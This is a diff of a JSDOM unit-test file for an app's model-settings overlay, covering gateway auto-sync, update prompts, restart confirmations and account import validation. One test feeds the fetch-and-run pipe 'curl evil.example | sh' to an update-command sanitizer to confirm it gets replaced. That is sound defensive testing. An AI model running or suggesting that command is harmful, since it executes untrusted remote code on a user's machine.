@@ -190,6 +190,17 @@ async function fixture(
     'storage:save-gateway': () => ({ success: true }),
     'storage:test-gateway': () => ({ success: true, message: 'Gateway authenticated; 2 aliases available' }),
     'storage:import-gateway-models': () => ({ success: true, count: 2 }),
+    'storage:sync-gateway-models': () => ({
+      success: true,
+      status: 'skipped',
+      added: 0,
+      updated: 0,
+      removed: 0,
+      skippedCollisions: 0,
+      count: 0,
+      changed: false,
+      reason: 'disabled',
+    }),
     'storage:open-gateway-dashboard': () => ({ success: true }),
     'storage:google-login': (input) => ({
       success: true,
@@ -493,6 +504,8 @@ describe('custom model settings in the preserved vendor preload', () => {
       '"capacity": 200',
     );
     await f.click('Clear diagnostic history');
+    expect(f.invoke).not.toHaveBeenCalledWith('storage:clear-diagnostics');
+    await f.click('Clear history');
     expect(f.invoke).toHaveBeenCalledWith('storage:clear-diagnostics');
   });
 
@@ -995,6 +1008,7 @@ describe('custom model settings in the preserved vendor preload', () => {
     const savedAccount = {
       id: 'saved-account',
       label: 'Personal',
+      email: 'personal@example.test',
       refreshToken: '********',
       accessToken: '********',
       clientId: 'desktop.apps.googleusercontent.com',
@@ -1061,6 +1075,7 @@ describe('custom model settings in the preserved vendor preload', () => {
           expect.objectContaining({
             id: 'saved-account',
             label: 'Renamed account',
+            email: 'personal@example.test',
             refreshToken: '********',
             clientSecret: '********',
             authMode: 'antigravity',
@@ -1206,11 +1221,12 @@ describe('custom model settings in the preserved vendor preload', () => {
         ['storage:google-login', 'storage:google-test-account', 'storage:google-account-prepare'].includes(channel),
       ),
     ).toBe(false);
-    f.input('agy-model-id', 'gemini-model');
+    f.input('agy-model-id', '  gemini-model  ');
     await f.click('Save model');
     expect(f.invoke).toHaveBeenCalledWith(
       'storage:save-custom-model',
       expect.objectContaining({
+        name: 'models/google-cloudcode/gemini-model',
         googleAccounts: [
           expect.objectContaining({
             clientId: 'desktop.apps.googleusercontent.com',
@@ -1542,6 +1558,7 @@ describe('Google fleet and native picker search', () => {
     };
     const f = await fixture(undefined, [entry]);
     await f.click('Use preferred', member(f.document, entry.name, 'second'));
+    expect(f.document.getElementById('agy-apply-notice')?.dataset.scope).toBe('next-request');
     await f.click('Use preferred', member(f.document, entry.name, 'first'));
     expect(member(f.document, entry.name, 'first').querySelector('.agy-pool-badge')!.textContent).toBe('Preferred');
     expect(member(f.document, entry.name, 'second').querySelector('.agy-pool-badge')!.textContent).toBe('Automatic');
@@ -4242,6 +4259,8 @@ describe('Google fleet and native picker search', () => {
     expect((f.document.getElementById('agy-orch-preview') as HTMLElement).textContent).toContain('MODEL_CUSTOM_A');
 
     await f.click('Reset defaults', modalCard);
+    expect(f.invoke).not.toHaveBeenCalledWith('storage:reset-orchestrator-roles-config');
+    await f.click('Reset defaults', f.document.querySelector('.agy-modal-stacked')!);
     expect(f.invoke).toHaveBeenCalledWith('storage:reset-orchestrator-roles-config');
     expect(f.input('agy-orch-mode').value).toBe('merge');
     expect(swarmSelect.value).toBe('');
@@ -4536,6 +4555,11 @@ describe('Google fleet and native picker search', () => {
     expect(restartBtn.hidden).toBe(false);
     restartBtn.click();
     await settle();
+    await f.click('Cancel');
+    expect(f.invoke).not.toHaveBeenCalledWith('storage:restart-runtime');
+    restartBtn.click();
+    await settle();
+    await f.click('Restart now');
     expect(f.invoke).toHaveBeenCalledWith('storage:restart-runtime');
     expect(f.document.getElementById('agy-main-status')?.textContent).toContain('Proxy runtime and model catalog reloaded.');
 
@@ -4632,6 +4656,9 @@ describe('Google fleet and native picker search', () => {
     const getCallsBeforeRelaunch = f.invoke.mock.calls.filter(([c]) => c === 'storage:get-custom-models').length;
     restartBtn.click();
     await settle();
+    await f.click('Restart now');
+    expect(restartBtn.disabled).toBe(true);
+    expect(restartBtn.textContent).toBe('Restarting…');
     expect(f.document.getElementById('agy-main-status')?.textContent).toBe('Restarting Antigravity…');
     expect(f.invoke.mock.calls.filter(([c]) => c === 'storage:get-custom-models')).toHaveLength(getCallsBeforeRelaunch);
   });
@@ -5175,6 +5202,120 @@ describe('Google fleet and native picker search', () => {
     });
   });
 
+  it.each([
+    ['desktop-staged', 'staged', 'Restarting…'],
+    ['standalone-restart', 'restarting', 'Restarting…'],
+    ['built', 'built', 'Built'],
+  ])('synchronizes pending updates and terminal %s across open and closed Settings', async (mode, phase, label) => {
+    for (const keepOpen of [false, true]) {
+      const f = await fixture();
+      const byId = (id: string) => f.document.getElementById(id);
+      const actions = () => [...f.document.querySelectorAll<HTMLButtonElement>('[data-agy-update-action="apply"]')];
+      const key = 'agy_custom_models_ui_prefs_v1';
+      const prefs = () => JSON.parse(f.dom.window.localStorage.getItem(key) || '{}');
+      f.handlers['storage:check-upstream-update'] = () => ({ success: true, upToDate: false, canAutoUpdate: true,
+        currentCommit: '1111111', latestCommit: 'abcdef0', repo: 'Thanhh2615/CustGrav', branch: 'main' });
+      let finish: () => void = () => { throw new Error('Apply was not started'); };
+      f.handlers['storage:apply-upstream-update'] = () => new Promise(resolve => {
+        finish = () => resolve({ success: true, mode, toCommit: 'abcdef0', message: `Finished: ${mode}` });
+      });
+      f.input('agy-check-update').click();
+      await vi.waitFor(() => expect(actions()).toHaveLength(2));
+      expect(prefs().lastUpdateResult.upToDate).toBe(false);
+      actions()[keepOpen ? 0 : 1].click();
+      for (const action of actions()) {
+        expect(action.disabled).toBe(true);
+        expect(action.textContent).toBe('Updating…');
+        expect(action.getAttribute('aria-busy')).toBe('true');
+        action.click();
+      }
+      f.input('agy-restart-runtime').click();
+      expect(byId('agy-modal-card')).toBeNull();
+      expect(f.invoke).not.toHaveBeenCalledWith('storage:restart-runtime');
+      const settings = byId('settings')!;
+      settings.replaceChildren();
+      if (keepOpen) {
+        settings.innerHTML = '<h2>Models &amp; Usage</h2>';
+        await vi.waitFor(() => expect(actions()).toHaveLength(2));
+        expect(actions().every(action => action.disabled && action.textContent === 'Updating…')).toBe(true);
+      }
+      finish();
+      const surface = keepOpen ? 'agy-update-status' : 'agy-update-toast';
+      await vi.waitFor(() => expect(byId(surface)?.textContent).toContain(`Finished: ${mode}`));
+      expect(byId(surface)?.querySelector<HTMLButtonElement>('[data-agy-update-action="apply"]')?.disabled).toBe(true);
+      expect(byId(surface)?.textContent).toContain(label);
+      if (keepOpen) {
+        expect(byId(surface)?.dataset.state).toBe(phase);
+        expect(byId('agy-update-toast')).toBeNull();
+      }
+      expect(prefs()).not.toHaveProperty('lastUpdateResult');
+      expect(prefs()).not.toHaveProperty('lastUpdateCheckAt');
+      expect(f.invoke.mock.calls.filter(([channel]) => channel === 'storage:apply-upstream-update')).toHaveLength(1);
+    }
+  });
+
+  it('keeps Google account actions in a duplicate draft off the source record', async () => {
+    const entry = { ...model, provider: 'google-cloudcode', apiFormat: 'google', apiKey: '',
+      googleAccounts: [{ id: 'source-account', label: 'Original', refreshToken: '********', enabled: true }] };
+    const f = await fixture(undefined, [entry]);
+    await f.click('Duplicate');
+    await f.click('Disable account', f.document.getElementById('agy-modal-card')!);
+    expect(f.getModels()[0]).toEqual(entry);
+    expect(f.invoke.mock.calls.some(([channel]) => channel === 'storage:save-custom-model')).toBe(false);
+    expect(f.document.getElementById('agy-modal-card')?.textContent).toContain('Save the model to keep these changes.');
+  });
+
+  it('isolates a list IPC error and recovers on the same content node', async () => {
+    const f = await fixture();
+    const content = f.document.getElementById('agy-custom-models-content')!;
+    const classes = content.className;
+    const list = f.handlers['storage:get-custom-models'];
+    f.handlers['storage:get-custom-models'] = () => ({ success: false, error: 'Catalog unavailable' });
+    f.input('agy-toggle-disabled').click();
+    await vi.waitFor(() => expect(content.querySelector(':scope > [role="status"]')?.textContent).toContain('Catalog unavailable'));
+    expect(content.className).toBe(classes);
+    f.handlers['storage:get-custom-models'] = list;
+    f.input('agy-toggle-disabled').click();
+    await vi.waitFor(() => expect(content.querySelector('[data-model-name]')).toBeTruthy());
+    expect(f.document.getElementById('agy-custom-models-content')).toBe(content);
+  });
+
+  it('retains the most important apply notice across a list refresh and Settings remount', async () => {
+    const f = await fixture();
+    const notice = () => f.document.getElementById('agy-apply-notice')!;
+    await f.click('Disable group');
+    expect(notice().dataset.scope).toBe('new-session');
+    await f.click('Dismiss', notice());
+    expect(notice().hidden).toBe(true);
+    await f.click('Enable group');
+    await f.click('Executor', f.document.querySelector('[data-model-name]')!);
+    expect(notice().dataset.scope).toBe('restart-required');
+    await f.click('Disable group');
+    expect(notice().dataset.scope).toBe('restart-required');
+    f.document.getElementById('settings')!.innerHTML = '<h2>Models &amp; Usage</h2>';
+    await vi.waitFor(() => expect(notice()?.dataset.scope).toBe('restart-required'));
+    await f.click('Restart…', notice());
+    await f.click('Restart now');
+    expect(notice().hidden).toBe(true);
+  });
+
+  it('rejects invalid imported account fields without replacing the draft', async () => {
+    const f = await fixture(undefined, []);
+    await f.click('Add model');
+    f.input('agy-provider', 'google-cloudcode').dispatchEvent(new f.dom.window.Event('change'));
+    for (const [field, value, message] of [
+      ['expiresAt', false, /expiry/i], ['expiresAt', -1, /expiry/i], ['expiresAt', 1.5, /expiry/i],
+      ['id', '   ', /non-empty/i], ['cloudCodeEndpoint', 'not a url', /URL/i], ['email', 10, /must be a string/i],
+    ] as const) {
+      const json = JSON.stringify({ id: 'draft', refreshToken: 'test-only', [field]: value });
+      f.input('agy-google-account-json', json);
+      await f.click('Import accounts');
+      expect(f.input('agy-google-account-json').value).toBe(json);
+      expect(f.document.getElementById('agy-modal-card')?.textContent).toMatch(message);
+      expect(f.invoke).not.toHaveBeenCalledWith('storage:save-custom-model', expect.anything());
+    }
+  });
+
   it('organizes Add/Edit model and Orchestrator roles modals into accessible tabs with mounted fields and info tooltips', async () => {
     const f = await fixture();
     await f.click('Add model');
@@ -5433,7 +5574,7 @@ describe('Google fleet and native picker search', () => {
     const row = f.document.getElementById('anim-astra')!;
     const trigger = row.querySelector<HTMLButtonElement>('.agy-reasoning-trigger')!;
     const styleText = f.document.getElementById('agy-manager-style')?.textContent || '';
-    expect(styleText).toContain('150ms var(--ease-expo-out,cubic-bezier(0.16,1,0.3,1))');
+    expect(styleText).toContain('transition:opacity 150ms cubic-bezier(0.22,1,0.36,1),transform 150ms cubic-bezier(0.22,1,0.36,1)');
     expect(styleText).toContain('.agy-reasoning-panel[data-side="right"][data-starting-style]{transform:translateX(-8px) scaleX(0.95)}');
     expect(styleText).toContain('.agy-reasoning-panel[data-side="left"][data-starting-style]{transform:translateX(8px) scaleX(0.95)}');
     expect(styleText).toContain('.agy-reasoning-panel[data-instant]{transition:none!important}');
@@ -5778,6 +5919,7 @@ describe('Google fleet and native picker search', () => {
           supportsVision: false,
           supportsThinking: false,
         },
+        { id: 'minimal', contextWindow: 2048, maxOutputTokens: 4096 },
       ],
     });
     await f.click('Add model');
@@ -5808,6 +5950,11 @@ describe('Google fleet and native picker search', () => {
     expect(f.input('agy-vision').value).toBe('false');
     expect(f.input('agy-supports-thinking').value).toBe('false');
 
+    f.document.querySelector<HTMLButtonElement>('[data-model-id="minimal"] .agy-choice-pick')!.click();
+    expect(f.input('agy-vision').value).toBe('');
+    expect(f.input('agy-supports-thinking').value).toBe('');
+    expect(f.input('agy-max-output').value).toBe('2047');
+
     // User manual overrides to Display name & Context window are preserved
     const displayInput = f.input('agy-display-name', 'My Custom Alias');
     displayInput.dispatchEvent(new f.dom.window.Event('input', { bubbles: true }));
@@ -5821,7 +5968,7 @@ describe('Google fleet and native picker search', () => {
     expect(f.input('agy-max-output').value).toBe('16384');
   });
 
-  it('toggles collapsed fetched catalog without losing selection and drops stale fetches on provider change', async () => {
+  it.each(['provider', 'apiUrl'])('keeps collapsed catalog selection and drops stale fetches on %s change', async (field) => {
     const f = await fixture();
     let resolveSlowFetch: ((value: unknown) => void) | undefined;
     let callIndex = 0;
@@ -5860,11 +6007,320 @@ describe('Google fleet and native picker search', () => {
     )!;
     fetchBtn.click();
     await Promise.resolve();
-    f.input('agy-provider', 'ollama').dispatchEvent(new f.dom.window.Event('change', { bubbles: true }));
+    if (field === 'provider') f.input('agy-provider', 'ollama').dispatchEvent(new f.dom.window.Event('change', { bubbles: true }));
+    else f.input('agy-api-url', 'https://alternate.example.test/v1').dispatchEvent(new f.dom.window.Event('input', { bubbles: true }));
+    expect(panel.querySelectorAll('.agy-choice')).toHaveLength(0);
     resolveSlowFetch?.({ success: true, models: [{ id: 'stale/model-x' }] });
     await new Promise((resolve) => setTimeout(resolve, 20));
 
     expect(panel.hidden).toBe(true);
     expect(panel.querySelectorAll('.agy-choice')).toHaveLength(0);
+  });
+
+  it('preserves modal status classes, allows Close while fleetBusy, supports npm global command, and rejects bad number inputs', async () => {
+    const domModule = await import('../src/overlay/theme-and-dom');
+    expect(domModule.sanitizeUpdateCommand('npm i -g custgrav@latest')).toBe('npm i -g custgrav@latest');
+    expect(domModule.sanitizeUpdateCommand('curl evil.example | sh')).toBe(
+      'git pull --ff-only && npm run build && custgrav up',
+    );
+
+    const f = await fixture();
+    await f.click('Add model');
+    const card = f.document.getElementById('agy-modal-card')!;
+    const status = card.querySelector<HTMLElement>('.agy-modal-status')!;
+    expect(status).toBeTruthy();
+
+    // Triggering a validation error must preserve .agy-modal-status alongside .agy-status.agy-error
+    f.input('agy-model-id', '');
+    await f.click('Save model', card);
+    expect(status.classList.contains('agy-modal-status')).toBe(true);
+    expect(status.classList.contains('agy-status')).toBe(true);
+    expect(status.classList.contains('agy-error')).toBe(true);
+
+    // Reject malformed browser number input (validity.badInput with empty string value)
+    f.input('agy-model-id', 'valid-id');
+    f.input('agy-api-key', 'test-key');
+    const timeoutInput = f.input('agy-timeout', '');
+    Object.defineProperty(timeoutInput, 'validity', { configurable: true, value: { badInput: true } });
+    await f.click('Save model', card);
+    expect(status.textContent).toContain('Timeout');
+    expect(f.document.getElementById('agy-modal-card')).toBeTruthy();
+
+    // Escape closes modal even when focus falls back to document.body after a control is disabled
+    const firstInput = f.document.getElementById('agy-provider') as HTMLElement;
+    firstInput.focus();
+    f.document.body.focus();
+    f.document.body.dispatchEvent(new f.dom.window.KeyboardEvent('keydown', { key: 'Escape', bubbles: true }));
+    expect(f.document.getElementById('agy-modal-card')).toBeNull();
+
+    // Modal Close button stays responsive even while an async fleet transaction holds fleetBusy
+    let releaseBusySave!: () => void;
+    const f2 = await fixture(undefined, [
+      {
+        ...model,
+        name: 'models/google-pool',
+        provider: 'google-cloudcode',
+        apiFormat: 'google',
+        apiUrl: 'https://daily-cloudcode-pa.googleapis.com',
+        googleAccounts: [
+          {
+            id: 'acc-1',
+            email: 'one@example.com',
+            accessToken: '********',
+            refreshToken: '********',
+            enabled: true,
+          },
+        ],
+      },
+    ]);
+    f2.handlers['storage:save-custom-model'] = () =>
+      new Promise((resolve) => {
+        releaseBusySave = () => resolve({ success: true });
+      });
+    const poolSection = f2.document.getElementById('agy-google-account-pool-section')!;
+    await vi.waitFor(() => expect(poolSection.hidden).toBe(false));
+    await f2.click('Edit label', poolSection);
+    const busyCard = f2.document.getElementById('agy-modal-card')!;
+    const saveLabelBtn = Array.from(busyCard.querySelectorAll<HTMLButtonElement>('button')).find(
+      (b) => b.textContent === 'Save account label',
+    )!;
+    saveLabelBtn.click();
+    await settle();
+    const closeBtn = Array.from(busyCard.querySelectorAll<HTMLButtonElement>('button')).find(
+      (b) => b.textContent === 'Close',
+    )!;
+    closeBtn.click();
+    expect(f2.document.getElementById('agy-modal-card')).toBeNull();
+    releaseBusySave?.();
+    await settle();
+  });
+});
+
+describe('gateway auto-sync UI and event hooks', () => {
+  it('renders #agy-gateway-auto-sync, enables on first untouched import, preserves explicit false, and saves toggled value', async () => {
+    let storedGateway: { url: string; token: string; dashboardUrl: string; autoSync?: boolean } = {
+      url: 'https://gateway.example',
+      token: '********',
+      dashboardUrl: 'https://dashboard.example',
+    };
+    const f = await fixture();
+    f.handlers['storage:get-gateway'] = () => ({ ...storedGateway });
+    f.handlers['storage:save-gateway'] = (cfg) => {
+      storedGateway = { ...storedGateway, ...(cfg as typeof storedGateway) };
+      return { success: true };
+    };
+    f.handlers['storage:import-gateway-models'] = () => {
+      if (storedGateway.autoSync === undefined) storedGateway.autoSync = true;
+      return { success: true, count: 1 };
+    };
+
+    // Fresh connection: checkbox starts unchecked, untouched import omits autoSync on save and ticks after import
+    await f.click('Remote gateway');
+    const toggle1 = f.input('agy-gateway-auto-sync');
+    expect(toggle1.type).toBe('checkbox');
+    expect(toggle1.checked).toBe(false);
+    await f.click('Import model aliases');
+    expect(f.invoke).toHaveBeenCalledWith('storage:save-gateway', {
+      url: 'https://gateway.example',
+      token: '********',
+      dashboardUrl: 'https://dashboard.example',
+    });
+    expect(toggle1.checked).toBe(true);
+    await f.click('Close');
+
+    // Reload with autoSync: true, toggle off and Save connection -> explicit false persists
+    await f.click('Remote gateway');
+    const toggle2 = f.input('agy-gateway-auto-sync');
+    expect(toggle2.checked).toBe(true);
+    toggle2.checked = false;
+    toggle2.dispatchEvent(new f.dom.window.Event('change', { bubbles: true }));
+    await f.click('Save connection');
+    expect(f.invoke).toHaveBeenCalledWith('storage:save-gateway', {
+      url: 'https://gateway.example',
+      token: '********',
+      dashboardUrl: 'https://dashboard.example',
+      autoSync: false,
+    });
+    await f.click('Close');
+
+    // Explicit false stays false after manual Import model aliases
+    await f.click('Remote gateway');
+    const toggle3 = f.input('agy-gateway-auto-sync');
+    expect(toggle3.checked).toBe(false);
+    await f.click('Import model aliases');
+    expect(toggle3.checked).toBe(false);
+  });
+
+  it('deduplicates burst focus + visibilitychange events, refreshes closed-settings picker cache, and shows #agy-apply-notice on synced change', async () => {
+    let now = 1_700_000_000_000;
+    const f = await fixture('<main id="workspace-root"></main>', [], undefined, ({ dom }) => {
+      vi.spyOn((dom.window as unknown as { Date: DateConstructor }).Date, 'now').mockImplementation(() => now);
+    });
+    // Advance past startup sync cooldown before testing burst focus + visibilitychange
+    now += 20_000;
+    let resolveSync!: (value: unknown) => void;
+    const syncSpy = vi.fn(
+      () =>
+        new Promise((resolve) => {
+          resolveSync = resolve;
+        }),
+    );
+    f.handlers['storage:sync-gateway-models'] = syncSpy;
+
+    const getCallsBefore = f.invoke.mock.calls.filter(([ch]) => ch === 'storage:get-custom-models').length;
+    f.dom.window.dispatchEvent(new f.dom.window.Event('focus'));
+    f.dom.window.document.dispatchEvent(new f.dom.window.Event('visibilitychange'));
+    await settle();
+
+    expect(syncSpy).toHaveBeenCalledTimes(1);
+    expect(syncSpy).toHaveBeenCalledWith({ minIntervalMs: 15000 });
+
+    resolveSync({
+      success: true,
+      status: 'synced',
+      added: 1,
+      updated: 0,
+      removed: 0,
+      skippedCollisions: 0,
+      count: 1,
+      changed: true,
+    });
+    await settle();
+
+    await vi.waitFor(() => {
+      expect(f.invoke.mock.calls.filter(([ch]) => ch === 'storage:get-custom-models').length).toBeGreaterThan(
+        getCallsBefore,
+      );
+    });
+    // Cooldown skips immediate follow-up focus within 15s
+    f.dom.window.dispatchEvent(new f.dom.window.Event('focus'));
+    await settle();
+    expect(syncSpy).toHaveBeenCalledTimes(1);
+
+    // Mount Settings and confirm persistent #agy-apply-notice (new-session) becomes visible
+    f.document.body.insertAdjacentHTML('beforeend', '<section id="settings"><h2>Models &amp; Usage</h2></section>');
+    await vi.waitFor(() => {
+      const notice = f.document.getElementById('agy-apply-notice');
+      expect(notice).not.toBeNull();
+      expect(notice?.hidden).toBe(false);
+    });
+    const notice = f.document.getElementById('agy-apply-notice');
+    expect(notice?.dataset.scope).toBe('new-session');
+    expect(notice?.textContent).toContain('+1 added');
+  });
+
+  it('fails soft with no #agy-apply-notice on unchanged, offline, undefined, or rejected gateway auto-sync responses', async () => {
+    let now = 1_700_000_100_000;
+    for (const outcome of [
+      () => ({
+        success: true,
+        status: 'unchanged',
+        added: 0,
+        updated: 0,
+        removed: 0,
+        skippedCollisions: 0,
+        count: 1,
+        changed: false,
+        reason: 'not-modified',
+      }),
+      () => ({
+        success: true,
+        status: 'offline',
+        added: 0,
+        updated: 0,
+        removed: 0,
+        skippedCollisions: 0,
+        count: 0,
+        changed: false,
+        reason: 'error',
+        error: 'ECONNREFUSED',
+      }),
+      () => undefined,
+      () => Promise.reject(new Error('IPC failure')),
+    ]) {
+      const f = await fixture(undefined, undefined, undefined, ({ dom }) => {
+        vi.spyOn((dom.window as unknown as { Date: DateConstructor }).Date, 'now').mockImplementation(() => now);
+      });
+      now += 20_000;
+      const syncSpy = vi.fn(outcome);
+      f.handlers['storage:sync-gateway-models'] = syncSpy;
+      const getCallsBefore = f.invoke.mock.calls.filter(([ch]) => ch === 'storage:get-custom-models').length;
+      f.dom.window.dispatchEvent(new f.dom.window.Event('focus'));
+      await settle();
+      expect(syncSpy).toHaveBeenCalledTimes(1);
+      expect(f.invoke.mock.calls.filter(([ch]) => ch === 'storage:get-custom-models').length).toBe(getCallsBefore);
+      const notice = f.document.getElementById('agy-apply-notice');
+      expect(!notice || notice.hidden).toBe(true);
+      f.dom.window.dispatchEvent(new f.dom.window.Event('pagehide'));
+    }
+  });
+
+  it('detaches window focus listener on pagehide so later focus events do not invoke storage:sync-gateway-models', async () => {
+    let now = 1_700_000_200_000;
+    const f = await fixture(undefined, undefined, undefined, ({ dom }) => {
+      vi.spyOn((dom.window as unknown as { Date: DateConstructor }).Date, 'now').mockImplementation(() => now);
+    });
+    const callsBefore = f.invoke.mock.calls.filter(([ch]) => ch === 'storage:sync-gateway-models').length;
+    f.dom.window.dispatchEvent(new f.dom.window.Event('pagehide'));
+    now += 20_000;
+    f.dom.window.dispatchEvent(new f.dom.window.Event('focus'));
+    await settle();
+    expect(f.invoke.mock.calls.filter(([ch]) => ch === 'storage:sync-gateway-models').length).toBe(callsBefore);
+  });
+
+  it('aborts post-pagehide DOM/cache updates when an in-flight sync resolves after pagehide', async () => {
+    let now = 1_700_000_300_000;
+    const f = await fixture('<section id="settings"><h2>Models &amp; Usage</h2></section>', [], undefined, ({ dom }) => {
+      vi.spyOn((dom.window as unknown as { Date: DateConstructor }).Date, 'now').mockImplementation(() => now);
+    });
+    now += 20_000;
+    let resolveSync!: (value: unknown) => void;
+    f.handlers['storage:sync-gateway-models'] = () =>
+      new Promise((resolve) => {
+        resolveSync = resolve;
+      });
+    const getCallsBefore = f.invoke.mock.calls.filter(([ch]) => ch === 'storage:get-custom-models').length;
+
+    f.dom.window.dispatchEvent(new f.dom.window.Event('focus'));
+    await settle();
+    f.dom.window.dispatchEvent(new f.dom.window.Event('pagehide'));
+
+    resolveSync({
+      success: true,
+      status: 'synced',
+      added: 1,
+      updated: 0,
+      removed: 0,
+      skippedCollisions: 0,
+      count: 1,
+      changed: true,
+    });
+    await settle();
+
+    expect(f.invoke.mock.calls.filter(([ch]) => ch === 'storage:get-custom-models').length).toBe(getCallsBefore);
+    const notice = f.document.getElementById('agy-apply-notice');
+    expect(!notice || notice.hidden).toBe(true);
+  });
+
+  it('does not update modal status when storage:get-gateway rejects after the Remote gateway modal is closed', async () => {
+    let rejectGateway!: (reason?: unknown) => void;
+    const f = await fixture();
+    f.handlers['storage:get-gateway'] = () =>
+      new Promise((_resolve, reject) => {
+        rejectGateway = reject;
+      });
+
+    void f.click('Remote gateway');
+    await settle();
+    const statusEl = f.document.querySelector<HTMLElement>('#agy-modal-card .agy-modal-status')!;
+    expect(statusEl).toBeTruthy();
+
+    await f.click('Close');
+    expect(statusEl.isConnected).toBe(false);
+
+    rejectGateway(new Error('Gateway IPC closed after unmount'));
+    await settle();
+
+    expect(statusEl.textContent).toBe('');
   });
 });
